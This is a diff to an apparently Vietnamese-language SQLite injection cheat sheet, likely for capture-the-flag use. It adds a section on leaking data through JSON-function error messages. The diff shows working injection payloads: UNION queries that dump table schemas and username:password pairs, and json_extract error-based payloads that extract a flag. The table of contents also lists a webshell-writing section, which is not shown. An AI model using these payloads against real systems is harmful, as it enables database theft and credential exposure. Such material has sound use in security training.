@@ -9,6 +9,7 @@ SQLite là một tệp cơ sở dữ liệu nằm ngay cạnh ứng dụng, khô
 - [Thông tin chung](#thông-tin-chung)
 - [Liệt kê bảng và cột](#liệt-kê-bảng-và-cột)
 - [UNION mẫu](#union-mẫu)
+- [Lấy dữ liệu qua thông báo lỗi](#lấy-dữ-liệu-qua-thông-báo-lỗi)
 - [Blind](#blind)
 - [Stacked queries và ghi webshell](#stacked-queries-và-ghi-webshell)
 - [Vượt bộ lọc](#vượt-bộ-lọc)
@@ -46,6 +47,17 @@ x' UNION SELECT group_concat(name),NULL FROM sqlite_master WHERE type='table'-- 
 x' UNION SELECT group_concat(sql),NULL FROM sqlite_master-- -
 x' UNION SELECT group_concat(username||':'||password),NULL FROM users-- -
 ```
+
+## Lấy dữ liệu qua thông báo lỗi
+
+SQLite không có `extractvalue` hay phép ép kiểu báo lỗi như MySQL, PostgreSQL. Nhưng các hàm JSON (có sẵn từ bản 3.38) in nguyên đường dẫn JSON sai vào thông báo lỗi. Biến flag thành "đường dẫn JSON" là nó hiện ra:
+
+```text
+Ao thun' AND json_extract('{}',(SELECT flag FROM flags))-- -
+x' UNION SELECT json_extract('{}',(SELECT group_concat(flag) FROM flags)),NULL-- -
+```
+
+Kết quả thử: `bad JSON path: 'FLAG{...}'`. Dòng đầu phải dùng một giá trị có thật (`Ao thun`). Với `x'`, không dòng nào khớp nên SQLite khỏi tính vế `AND`, lỗi không xảy ra và bạn tưởng payload hỏng.
 
 ## Blind
 
